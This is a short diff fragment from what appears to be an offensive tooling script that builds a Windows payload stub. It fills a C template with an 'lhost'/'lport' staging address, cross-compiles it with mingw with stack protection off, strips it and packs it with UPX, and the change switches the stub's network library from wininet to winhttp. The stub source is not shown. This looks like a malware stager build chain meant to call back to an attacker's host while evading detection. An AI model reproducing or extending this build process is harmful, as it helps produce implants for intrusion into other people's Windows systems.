@@ -876,7 +876,7 @@ chmod +x /tmp/stub && \
             stub = _render_template(stub, {"lhost": stage_host, "lport": stage_port})
             _write("sessions/stub.c", stub)
             self.cmd(
-                "x86_64-w64-mingw32-gcc -o sessions/stub.exe sessions/stub.c -lwininet -ladvapi32 -s -Os -static -fno-stack-protector -lcrypt32 && upx sessions/stub.exe"
+                "x86_64-w64-mingw32-gcc -o sessions/stub.exe sessions/stub.c -lwinhttp -ladvapi32 -s -Os -static -fno-stack-protector -lcrypt32 && upx sessions/stub.exe"
             )
             self.cmd(compile_cw)
             self.cmd(command_mrhyde)
